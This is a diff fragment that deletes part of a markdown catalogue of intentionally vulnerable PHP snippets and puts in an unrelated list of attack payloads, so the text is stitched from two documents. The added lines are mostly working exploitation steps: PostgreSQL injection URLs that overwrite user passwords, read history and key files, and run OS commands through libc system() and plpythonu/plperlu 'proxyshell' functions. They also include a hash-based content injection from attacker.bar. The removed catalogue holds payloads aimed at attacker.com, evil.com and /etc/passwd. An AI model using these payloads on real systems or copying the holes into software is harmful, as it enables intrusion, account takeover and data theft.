-        $allowed_ext = ['jpg', 'jpeg', 'png'];
-        $ext = pathinfo($_FILES['photo']['name'], PATHINFO_EXTENSION);
-        if (in_array(strtolower($ext), $allowed_ext)) {
-            move_uploaded_file($_FILES['photo']['tmp_name'], "pictures/" . $_FILES['photo']['name']);
-        } else {
-            echo "Invalid file type.";
-        }
-    }
-    ?>
-    ```
-46. **File Upload with null byte in filename (older PHP)**
-    ```php
-    <?php
-    if(isset($_FILES['payload'])) {
-        // e.g. filename = shell.php%00.jpg
-        $target_path = "uploads/" . basename( $_FILES['payload']['name']);
-        move_uploaded_file($_FILES['payload']['tmp_name'], $target_path); // Null byte truncates filename
-    }
-    ?>
-    ```
-47. **File Upload relying on `getimagesize()` for validation (can be bypassed with crafted image)**
-    ```php
-    <?php
-    if (isset($_FILES['img_upload'])) {
-        if (getimagesize($_FILES['img_upload']['tmp_name'])) { // Checks if it's an image
-            // but doesn't prevent embedded PHP in image comments if server misconfigured
-            move_uploaded_file($_FILES['img_upload']['tmp_name'], "uploads/" . $_FILES['img_upload']['name']);
-        } else {
-            echo "Not a valid image.";
-        }
-    }
-    ?>
-    ```
-48. **Arbitrary File Deletion via upload path manipulation**
-    ```php
-    <?php
-    // Vulnerable if $fileName can be ../../important_file.txt and then a script tries to delete it
-    if (isset($_POST['delete_file_name'])) {
-        $fileName = $_POST['delete_file_name'];
-        if (file_exists("uploads/" . $fileName)) {
-            unlink("uploads/" . $fileName); // Can delete files outside 'uploads' if $fileName is ../../file
-        }
-    }
-    ?>
-    ```
-49. **File Upload leading to Stored XSS via filename**
-    ```php
-    <?php
-    if (isset($_FILES['attachment'])) {
-        $filename = $_FILES['attachment']['name']; // e.g., <img src=x onerror=alert(1)>.txt
-        move_uploaded_file($_FILES['attachment']['tmp_name'], "attachments/" . $filename);
-        echo "Uploaded: " . $filename; // If filename is displayed unescaped elsewhere
-    }
-    ?>
-    ```
-50. **File Upload where filename is used in an `include` statement later**
-    ```php
-    <?php
-    // Upload script
-    if (isset($_FILES['plugin'])) {
-        $plugin_name = $_FILES['plugin']['name']; // e.g., my_malicious_plugin.php
-        move_uploaded_file($_FILES['plugin']['tmp_name'], "plugins/" . $plugin_name);
-    }
-    // Later, in another file:
-    // include("plugins/" . $_GET['load_plugin']); // If load_plugin can be the uploaded filename
-    ?>
-    ```
 
----
+    var resource = location.hash.substring(1);
+    req.open("GET",resource,true);
+    req.send();
+</script>
 
-## Code Execution
+<body>
+    <div id="div1"></div>
+</body>
 
-These vulnerabilities allow an attacker to execute arbitrary PHP code on the server.
 
-51. **`eval()` with user input**
-    ```php
-    <?php
-    $code = $_GET['code'];
-    eval($code); // Highly dangerous
-    // e.g., ?code=phpinfo(); or ?code=system('ls');
-    ?>
-    ```
-52. **`assert()` with user input (PHP 5/7, string becomes code)**
-    ```php
-    <?php
-    $condition = $_GET['condition']; // e.g. "phpinfo()"
-    assert($condition); // In PHP 5/7 can execute code if string
-    ?>
-    ```
-53. **`create_function()` with user input (deprecated, but vulnerable)**
-    ```php
-    <?php
-    $arg = $_GET['arg'];
-    $funcBody = "return 'Hello ' . \$name . ' $arg';"; // $arg injected into code
-    $myFunc = create_function('$name', $funcBody);
-    echo $myFunc('Guest');
-    // Vulnerable if $arg is like "'; system('id'); //"
-    ?>
-    ```
-54. **`preg_replace()` with `/e` modifier (deprecated, RCE)**
-    ```php
-    <?php
-    $pattern = $_GET['pattern']; // e.g., /.*/e
-    $replacement = $_GET['replacement']; // e.g., system('id')
-    $subject = "test";
-    echo preg_replace($pattern, $replacement, $subject);
-    // Vulnerable: /e executes replacement as PHP code
-    ?>
-    ```
-55. **`mb_ereg_replace()` with `/e` option (RCE)**
-    ```php
-    <?php
-    $text = $_GET['text']; // e.g. phpinfo()
-    // mb_regex_encoding('UTF-8'); This might be needed
-    echo mb_ereg_replace("^(.*)$", "\\1", $text, "e");
-    // Vulnerable: 'e' option executes replacement
-    ?>
-    ```
-56. **Unsafe unserialization (`unserialize()`)**
-    ```php
-    <?php
-    class MyClass {
-        public $cmd;
-        function __destruct() {
-            if ($this->cmd) {
-                system($this->cmd);
-            }
-        }
-    }
-    $serializedData = $_GET['data'];
-    unserialize($serializedData); // If data is crafted O:7:"MyClass":1:{s:3:"cmd";s:2:"id";}
-    ?>
-    ```
-57. **`call_user_func_array()` with user-controlled function and arguments**
-    ```php
-    <?php
-    $func = $_GET['callback']; // e.g., system
-    $param = $_GET['param'];   // e.g., ls
-    call_user_func_array($func, [$param]);
-    // Vulnerable: Calls arbitrary function with arbitrary parameter
-    ?>
-    ```
-58. **`call_user_func()` with user-controlled function**
-    ```php
-    <?php
-    $functionName = $_GET['f']; // e.g., phpinfo
-    call_user_func($functionName);
-    // Vulnerable: Calls arbitrary function
-    ?>
-    ```
-59. **`array_map()` with user-controlled callback**
-    ```php
-    <?php
-    $command = $_GET['cmd_to_run']; // e.g., id
-    $items = [$command];
-    array_map('system', $items);
-    // Vulnerable: 'system' called with user input
-    ?>
-    ```
-60. **`register_shutdown_function()` with dynamic function name**
-    ```php
-    <?php
-    $func = $_GET['shutdown_func']; // e.g., shell_exec
-    $arg = $_GET['shutdown_arg'];   // e.g., 'cat /etc/passwd'
-    register_shutdown_function($func, $arg);
-    // Vulnerable: Code executed at shutdown
-    ?>
-    ```
+// 49 -
+profile.php
 
----
+// 50 -
+https://example.foo/main.php#profile.php
 
-## Session Vulnerabilities
+// 51 -
+https://example.foo/profile.php
 
-Weaknesses in session management can lead to session hijacking or fixation.
+// 52 -
+GET /profile.php HTTP/1.1
+Host: example.foo
+[...]
+Referer: https://example.foo/main.php
+Connection: keep-alive
 
-61. **Session Fixation**
-    ```php
-    <?php
-    if (isset($_GET['PHPSESSID'])) {
-        session_id($_GET['PHPSESSID']); // Attacker can set victim's session ID
-    }
-    session_start();
-    $_SESSION['logged_in'] = true;
-    ?>
-    ```
-62. **Session Hijacking (insufficient entropy in session ID, or exposed ID)**
-    ```php
-    <?php
-    // Not a direct code snippet, but conceptual:
-    // If session IDs are predictable or leaked (e.g., in URL and logged)
-    session_start();
-    if (!isset($_SESSION['user'])) { /* redirect to login */ }
-    // If an attacker can guess or steal a valid session ID
-    ?>
-    ```
-63. **Session Data Exposed/Logged (e.g., storing sensitive data in session then logging session)**
-    ```php
-    <?php
-    session_start();
-    $_SESSION['user_password_temp'] = $_POST['password']; // Bad practice
-    error_log("User session: " . print_r($_SESSION, true)); // Password might be logged
-    ?>
-    ```
-64. **Session variables directly used in queries (leads to SQLi via session)**
-    ```php
-    <?php
-    session_start();
-    // Assume $_SESSION['username'] was set from a tainted source initially
-    $conn = mysqli_connect("localhost", "user", "password", "database");
-    $result = mysqli_query($conn, "SELECT * FROM userdata WHERE user = '{$_SESSION['username']}'");
-    ?>
-    ```
-65. **Weak Session Regeneration after login**
-    ```php
-    <?php
-    session_start();
-    if (isset($_POST['username']) && $_POST['password'] == 'adminpass') { // Simplified login
-        $_SESSION['loggedin'] = true;
-        $_SESSION['username'] = $_POST['username'];
-        // Missing session_regenerate_id(true); vulnerable to fixation before login
-    }
-    ?>
-    ```
+HTTP/1.1 200 OK
+[...]
+Content-Length: 25
+Content-Type: text/html
 
----
+[Response Body]
 
-## Insecure Direct Object References (IDOR)
 
-IDOR occurs when an application provides direct access to objects based on user-supplied input.
+// 53 -
+example.foo
 
-66. **IDOR in fetching user data**
-    ```php
-    <?php
-    // Attacker changes 'user_id' to another user's ID
-    $userId = $_GET['user_id'];
-    $conn = mysqli_connect("localhost", "user", "password", "database");
-    $result = mysqli_query($conn, "SELECT * FROM user_profiles WHERE id = $userId");
-    // Vulnerable: No check if current logged-in user is allowed to see this profile
-    ?>
-    ```
-67. **IDOR in editing a document**
-    ```php
-    <?php
-    $docId = $_POST['document_id'];
-    $content = $_POST['content'];
-    // Vulnerable: Allows editing any document if ID is known, no ownership check
-    saveDocument($docId, $content);
-    ?>
-    ```
-68. **IDOR in deleting a message**
-    ```php
-    <?php
-    $messageId = $_GET['msg_id'];
-    // Vulnerable: Allows deleting any message if ID is known
-    deleteMessage($messageId);
-    ?>
-    ```
-69. **IDOR in file access (filename from user)**
-    ```php
-    <?php
-    $fileName = $_GET['file_name'];
-    // Assumes files are in a user-specific directory but doesn't enforce it based on session
-    // If $fileName can be "../otheruser/secret.txt"
-    readfile("user_uploads/" . $_SESSION['userid'] . "/" . $fileName); // If $_SESSION['userid'] is not used or can be manipulated
-    // More direct:
-    readfile("user_data/" . $fileName); // No check if logged-in user owns $fileName
-    ?>
-    ```
-70. **IDOR in API endpoint for resource modification**
-    ```php
-    // PUT /api/items/{itemId}
-    <?php
-    $itemId = $routeParams['itemId']; // from URL like /api/items/123
-    $newItemData = json_decode(file_get_contents('php://input'), true);
-    // Vulnerable: Updates item without checking if current user owns item 123
-    updateItemInDB($itemId, $newItemData);
-    ?>
-    ```
+// 54 -
+https://example.foo/main.php#https://attacker.bar/file.php
 
----
 
-## XML External Entity (XXE) Injection
+// 55 -
+https://attacker.bar/file.php
 
-XXE vulnerabilities occur when an XML parser processes user-supplied XML containing external entity declarations.
+// 56 -
+GET /file.php HTTP/1.1
+Host: attacker.bar
+[...]
+Referer: https://example.foo/main.php
+origin: https://example.foo
 
-71. **Basic XXE**
-    ```php
-    <?php
-    libxml_disable_entity_loader(false); // Essential for XXE to work
-    $xmlInput = $_POST['xml']; // e.g., <!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]><foo>&xxe;</foo>
-    $dom = new DOMDocument();
-    $dom->loadXML($xmlInput, LIBXML_NOENT | LIBXML_DTDLOAD); // LIBXML_NOENT enables entity processing
-    $data = simplexml_import_dom($dom);
-    echo $data;
-    ?>
-    ```
-72. **XXE via `simplexml_load_string()`**
-    ```php
-    <?php
-    libxml_disable_entity_loader(false);
-    $xmlPayload = file_get_contents('php://input'); // User provides malicious XML
-    $xml = simplexml_load_string($xmlPayload, "SimpleXMLElement", LIBXML_NOENT);
-    print_r($xml);
-    // Vulnerable: If XML contains XXE payload
-    ?>
-    ```
-73. **XXE via `simplexml_load_file()` (if file content is user-controlled)**
-    ```php
-    <?php
-    libxml_disable_entity_loader(false);
-    $xmlFile = $_GET['xmlfile']; // e.g., a file uploaded by user, or path traversal
-    $xml = simplexml_load_file($xmlFile, "SimpleXMLElement", LIBXML_NOENT);
-    print_r($xml);
-    // Vulnerable if $xmlFile contains XXE
-    ?>
-    ```
-74. **Blind XXE (Out-of-Band)**
-    ```php
-    <?php
-    libxml_disable_entity_loader(false);
-    $xmlInput = $_POST['xml']; // Payload like: <!DOCTYPE foo [ <!ENTITY % xxe SYSTEM "[http://attacker.com/log?data=](http://attacker.com/log?data=)"> %xxe; ]>
-    $dom = new DOMDocument();
-    $dom->loadXML($xmlInput, LIBXML_NOENT | LIBXML_DTDLOAD);
-    // No direct output, but request made to attacker.com
-    ?>
-    ```
-75. **XXE for SSRF**
-    ```php
-    <?php
-    libxml_disable_entity_loader(false);
-    // XML payload tries to access internal service:
-    // <!DOCTYPE foo [ <!ENTITY xxe SYSTEM "[http://169.254.169.254/latest/meta-data/](http://169.254.169.254/latest/meta-data/)"> ]><foo>&xxe;</foo>
-    $xmlData = $_POST['data'];
-    $doc = new DOMDocument();
-    $doc->loadXML($xmlData, LIBXML_NOENT | LIBXML_DTDLOAD);
-    $item = $doc->getElementsByTagName("item")->item(0);
-    echo $item->nodeValue;
-    ?>
-    ```
+HTTP/1.1 200 OK
+[...]
+Access-Control-Allow-Origin: *
+Content-Length: 92
+Content-Type: text/html
 
----
+Injected Content from attacker.bar <img src="#" onerror="alert('Domain: '+document.domain)">
 
-## Server-Side Request Forgery (SSRF)
 
-SSRF vulnerabilities allow an attacker to induce the server-side application to make HTTP requests to an arbitrary domain of the attacker's choosing.
+// 57 -
+https://www.example.com/news.php?id=1
 
-76. **SSRF via `file_get_contents()`**
-    ```php
-    <?php
-    $url = $_GET['url']; // e.g., http://internal-service/ or file:///etc/passwd
-    echo file_get_contents($url);
-    // Vulnerable: Fetches content from arbitrary URL
-    ?>
-    ```
-77. **SSRF via cURL (`curl_exec`)**
-    ```php
-    <?php
-    $targetUrl = $_GET['target'];
-    $ch = curl_init();
-    curl_setopt($ch, CURLOPT_URL, $targetUrl);
-    curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
-    $result = curl_exec($ch);
-    curl_close($ch);
-    echo $result;
-    // Vulnerable: Makes request to arbitrary URL
-    ?>
-    ```
-78. **SSRF using `fopen()` and `fpassthru()`**
-    ```php
-    <?php
-    $resource = $_GET['resource']; // e.g. [http://evil.com/secrets](http://evil.com/secrets)
-    $handle = fopen($resource, "rb");
-    fpassthru($handle);
-    fclose($handle);
-    // Vulnerable: Opens and streams data from arbitrary URL
-    ?>
-    ```
-79. **SSRF in image processing from URL**
-    ```php
-    <?php
-    $imageUrl = $_GET['image_url']; // e.g. [http://127.0.0.1:8080/admin](http://127.0.0.1:8080/admin)
-    $imageContent = file_get_contents($imageUrl); // Internal port scan possible
-    // process imageContent...
-    ?>
-    ```
-80. **Blind SSRF (no direct response, but server makes request)**
-    ```php
-    <?php
-    $serviceUrl = $_GET['service']; // e.g. [http://attacker-server.com/log_visit](http://attacker-server.com/log_visit)
-    $ch = curl_init($serviceUrl);
-    curl_setopt($ch, CURLOPT_NOBODY, true); // Doesn't get body, but request is made
-    curl_exec($ch);
-    curl_close($ch);
-    echo "Request sent.";
-    ?>
-    ```
+// 58 -
+https://www.example.com/store.php?id=1 AND 1::int=1
 
----
+// 59 -
+https://www.example.com/store.php?id=1 UNION ALL SELECT NULL,version(),NULL LIMIT 1 OFFSET 1--
 
-## Security Misconfiguration / Information Disclosure
+// 60 -
+PostgreSQL 8.3.1 on i486-pc-linux-gnu, compiled by GCC cc (GCC) 4.2.3 (Ubuntu 4.2.3-2ubuntu4)
 
-These vulnerabilities stem from improper server or application configuration or leaking sensitive information.
+// 61 -
+SUBSTR(str,index,offset)
 
-81. **Error Reporting exposing paths/variables**
-    ```php
-    <?php
-    ini_set('display_errors', 1); // Should be Off in production
-    error_reporting(E_ALL);
-    include("non_existent_file.php"); // Will show full path
-    ?>
-    ```
-82. **Verbose error messages (e.g., detailed SQL errors)**
-    ```php
-    <?php
-    $id = $_GET['id']; // e.g., '
-    $conn = mysqli_connect("localhost", "user", "badpassword", "db");
-    // If connection fails or query is malformed, detailed error might be shown to user
-    $result = mysqli_query($conn, "SELECT * FROM products WHERE id = $id");
-    if (!$result) {
-        die("MySQL Error: " . mysqli_error($conn)); // Exposes SQL error
-    }
-    ?>
-    ```
-83. **Directory Listing enabled on server**
-    ```
-    // This is a server configuration, not PHP code, but PHP apps run on such servers.
-    // e.g., Apache .htaccess missing "Options -Indexes"
-    // If a user navigates to a directory without an index file, all files are listed.
-    ```
-84. **Sensitive files in webroot (e.g., `.git` folder, config files)**
-    ```
-    // Not PHP code, but a deployment issue.
-    // e.g., `mv myapp/.git /var/www/html/`
-    // Attacker can access `http://site.com/.git/config`
-    ```
-85. **Hardcoded Credentials**
-    ```php
-    <?php
-    $db_user = "admin";
-    $db_pass = "P@$$wOrd123!"; // Hardcoded password
-    $conn = mysqli_connect("localhost", $db_user, $db_pass, "app_db");
-    ?>
-    ```
-86. **Use of Weak Cryptographic Algorithms**
-    ```php
-    <?php
-    $password = $_POST['password'];
-    $hashed_password = md5($password); // MD5 is weak for passwords
-    // store $hashed_password
-    ?>
-    ```
-87. **Disabled `httponly` flag for session cookies**
-    ```php
-    <?php
-    // By default, session.cookie_httponly might be 0 in php.ini
-    // This code doesn't set it, relying on default which might be insecure
-    session_start();
-    $_SESSION['data'] = "sensitive";
-    // Cookie accessible via JavaScript if httponly is false
-    ?>
-    ```
-88. **Disabled `secure` flag for session cookies over HTTPS**
-    ```php
-    <?php
-    // If site is HTTPS but session.cookie_secure is not set to true (or via session_set_cookie_params)
-    session_start();
-    // Cookie can be sent over HTTP if secure flag is missing
-    ?>
-    ```
-89. **Exposing `phpinfo()`**
-    ```php
-    <?php
-    // If a file with just phpinfo(); is accessible
-    phpinfo();
-    // Leaks vast amount of server configuration details
-    ?>
-    ```
-90. **Default Credentials for admin panels**
-    ```php
-    // Application specific, e.g., a CMS installed with "admin"/"admin"
-    // if ($user == 'admin' && $pass == 'admin') { /* login */ }
-    ```
+// 62 -
+CHR(104)||CHR(101)||CHR(108)||CHR(108)||CHR(111)
 
----
+// 63 -
+CREATE function pg_sleep(int) RETURNS int AS '/lib/libc.so.6', 'sleep' LANGUAGE 'C' STRICT
 
-## Other Vulnerabilities
+// 64 -
+select ascii('r')
+114
+select ascii('o')
+111
+select ascii('t')
+116
 
-91. **Uncontrolled Resource Consumption (Denial of Service)**
-    ```php
-    <?php
-    // e.g., processing a very large user-uploaded XML/JSON without limits
-    // or a loop based on user input
-    $count = $_GET['iterations']; // If very large, can exhaust CPU/memory
-    for ($i = 0; $i < $count; $i++) {
-        // some intensive operation
-        str_repeat("a", 10000);
-    }
-    ?>
-    ```
-92. **Open Redirect**
-    ```php
-    <?php
-    $redirectTo = $_GET['url'];
-    if (!empty($redirectTo)) {
-        header("Location: " . $redirectTo); // Vulnerable to redirection to malicious sites
-        exit;
-    }
-    ?>
-    ```
-93. **Use of `extract()` on `$_GET`/`$_POST` (Variable Overwriting)**
-    ```php
-    <?php
-    $isAdmin = false;
-    extract($_GET); // If ?isAdmin=1 is passed, $isAdmin becomes true
-    if ($isAdmin) {
-        echo "Welcome Admin!";
-    }
-    ?>
-    ```
-94. **PHP Object Injection (via `unserialize` with POP chain)**
-    ```php
-    <?php
-    class Logger {
-        private $logFile;
-        private $logData;
-        function __construct($file) { $this->logFile = $file; }
-        function log($message) { $this->logData = $message; }
-        function __destruct() { file_put_contents($this->logFile, $this->logData, FILE_APPEND); }
-    }
-    class Profile {
-        public $userData; // Can be an object
-        public $avatarFile;
-        function __wakeup() {
-            // If $userData is a crafted Logger object, and $avatarFile can control its filename
-            if (isset($this->userData)) {
-                // Vulnerability if $this->userData has a __destruct method that uses $this->avatarFile
-            }
-        }
-    }
-    // Attacker provides serialized Profile object where userData is a Logger object
-    // whose logFile points to e.g. shell.php and logData is PHP code.
-    unserialize($_GET['data']);
-    ?>
-    ```
-95. **Type Juggling Issues (Loose Comparison `==`)**
-    ```php
-    <?php
-    $inputPass = $_GET['pass']; // User sends "0e12345"
-    $storedHash = "0e98765"; // A hash that evaluates to 0 in scientific notation
-    if ($inputPass == $storedHash) { // '0e12345' == '0e98765' evaluates to TRUE due to type juggling
-        echo "Login successful!";
-    } else {
-        echo "Login failed.";
-    }
-    ?>
-    ```
-96. **HTTP Header Injection (CRLF Injection)**
-    ```php
-    <?php
-    $customHeaderValue = $_GET['header_val']; // e.g. "value\r\nLocation: [http://evil.com](http://evil.com)"
-    header("X-Custom-Header: " . $customHeaderValue);
-    // Can lead to response splitting, XSS, etc.
-    ?>
-    ```
-97. **Host Header Injection (e.g., in password reset links)**
-    ```php
-    <?php
-    $resetLink = "https://" . $_SERVER['HTTP_HOST'] . "/reset.php?token=123";
-    // If HTTP_HOST is controlled by attacker, they can craft the reset link.
-    // mail($userEmail, "Password Reset", "Click here: " . $resetLink);
-    echo "Reset link: " . $resetLink;
-    ?>
-    ```
-98. **LDAP Injection**
-    ```php
-    <?php
-    $username = $_POST['user'];
-    $password = $_POST['pass'];
-    $ds = ldap_connect("ldap.example.com");
-    // Vulnerable: $username directly in LDAP filter string
-    $filter = "(uid=" . $username . ")";
-    $search = ldap_search($ds, "ou=users,dc=example,dc=com", $filter);
-    // If $username is "*)(uid=*))(|(uid=*", it can change the query
-    ?>
-    ```
-99. **Insecure `unzip` operation (Path Traversal / Arbitrary Write)**
-    ```php
-    <?php
-    if (isset($_FILES['zipfile'])) {
-        $zip = new ZipArchive;
-        $res = $zip->open($_FILES['zipfile']['tmp_name']);
-        if ($res === TRUE) {
-            // No sanitization of filenames inside zip
-            $zip->extractTo('uploads/'); // If zip contains ../../etc/passwd
-            $zip->close();
-            echo 'Zip extracted.';
-        }
-    }
-    ?>
-    ```
-100. **Timing Attack on string comparison**
-    ```php
-    <?php
-    $secretToken = "S0m3S3cr3tT0k3nValue";
-    $userToken = $_GET['token'];
 
-    // Vulnerable comparison: exits early, execution time depends on how many leading chars match
-    function insecure_compare($a, $b) {
-        if (strlen($a) !== strlen($b)) return false;
-        for ($i = 0; $i < strlen($a); $i++) {
-            if ($a[$i] !== $b[$i]) {
-                return false;
-            }
-        }
-        return true;
-    }
+// 65 -
+chr(114)||chr(111)||chr(111)||chr(116)
 
-    if (insecure_compare($userToken, $secretToken)) {
-        echo "Access granted.";
-    } else {
-        echo "Access denied.";
-    }
-    // Should use hash_equals() for constant-time comparison
-    ?>
-    ```
+// 66 -
+https://www.example.com/store.php?id=1; UPDATE users SET PASSWORD=chr(114)||chr(111)||chr(111)||chr(116)--
 
----
+// 67 -
+SELECT user
+SELECT current_user
+SELECT session_user
+SELECT usename FROM pg_user
+SELECT getpgusername()
 
-Remember, this list is for **educational purposes only**. Always write secure code and use appropriate sanitization, validation, and security best practices.
+
+// 68 -
+https://www.example.com/store.php?id=1 UNION ALL SELECT user,NULL,NULL--
+https://www.example.com/store.php?id=1 UNION ALL SELECT current_user, NULL, NULL--
+
+
+// 69 -
+https://www.example.com/store.php?id=1 UNION ALL SELECT current_database(),NULL,NULL--
+
+// 70 -
+pg_read_file()
+
+// 71 -
+/store.php?id=1; CREATE TABLE file_store(id serial, data text)--
+/store.php?id=1; COPY file_store(data) FROM '/var/lib/postgresql/.psql_history'--
+
+
+// 72 -
+UNION Query SQL Injection
+
+// 73 -
+/store.php?id=1 UNION ALL SELECT NULL, NULL, max(id)::text FROM file_store LIMIT 1 OFFSET 1;--
+/store.php?id=1 UNION ALL SELECT data, NULL, NULL FROM file_store LIMIT 1 OFFSET 1;--
+/store.php?id=1 UNION ALL SELECT data, NULL, NULL FROM file_store LIMIT 1 OFFSET 2;--
+...
+...
+/store.php?id=1 UNION ALL SELECT data, NULL, NULL FROM file_store LIMIT 1 OFFSET 11;--
+
+
+// 74 -
+PostgreSQL 8.1
+
+// 75 -
+SELECT pg_read_file('server.key',0,1000);
+
+// 76 -
+/store.php?id=1; COPY file_store(data) TO '/var/lib/postgresql/copy_output'--
+
+// 77 -
+CREATE FUNCTION system(cstring) RETURNS int AS '/lib/libc.so.6', 'system' LANGUAGE 'C' STRICT
+
+// 78 -
+CREATE TABLE stdout(id serial, system_out text)
+
+// 79 -
+SELECT system('uname -a > /tmp/test')
+
+// 80 -
+COPY stdout(system_out) FROM '/tmp/test*'
+
+// 81 -
+SELECT system_out FROM stdout
+
+// 82 -
+/store.php?id=1; CREATE TABLE stdout(id serial, system_out text) --
+/store.php?id=1; CREATE FUNCTION system(cstring) RETURNS int AS '/lib/libc.so.6','system' LANGUAGE 'C'
+STRICT --
+/store.php?id=1; SELECT system('uname -a > /tmp/test') --
+/store.php?id=1; COPY stdout(system_out) FROM '/tmp/test' --
+/store.php?id=1 UNION ALL SELECT NULL,(SELECT system_out FROM stdout ORDER BY id DESC),NULL LIMIT 1 OFFSET 1--
+
+
+// 83 -
+CREATELANG
+
+// 84 -
+SELECT count(*) FROM pg_language WHERE lanname='plpythonu'
+
+// 85 -
+CREATE LANGUAGE plpythonu
+
+// 86 -
+CREATE FUNCTION proxyshell(text) RETURNS text AS 'import os; return os.popen(args[0]).read() 'LANGUAGE plpythonu
+
+// 87 -
+SELECT proxyshell(os command);
+
+// 88 -
+/store.php?id=1; CREATE FUNCTION proxyshell(text) RETURNS text AS ‘import os;return os.popen(args[0]).read()’ LANGUAGE plpythonu;--
+
+// 89 -
+/store.php?id=1 UNION ALL SELECT NULL, proxyshell('whoami'), NULL OFFSET 1;--
+
+// 90 -
+SELECT count(*) FROM pg_language WHERE lanname='plperlu'
+
+// 91 -
+CREATE LANGUAGE plperlu
+
+// 92 -
+CREATE FUNCTION proxyshell(text) RETURNS text AS 'open(FD,"$_[0] |");return join("",<FD>);' LANGUAGE plperlu
+
+// 93 -
+SELECT proxyshell(os command);
+
+// 94 -
+/store.php?id=1; CREATE FUNCTION proxyshell(text) RETURNS text AS 'open(FD,"$_[0] |");return join("",<FD>);' LANGUAGE plperlu;
+
+// 95 -
+/store.php?id=1 UNION ALL SELECT NULL, proxyshell('whoami'), NULL OFFSET 1;--
 
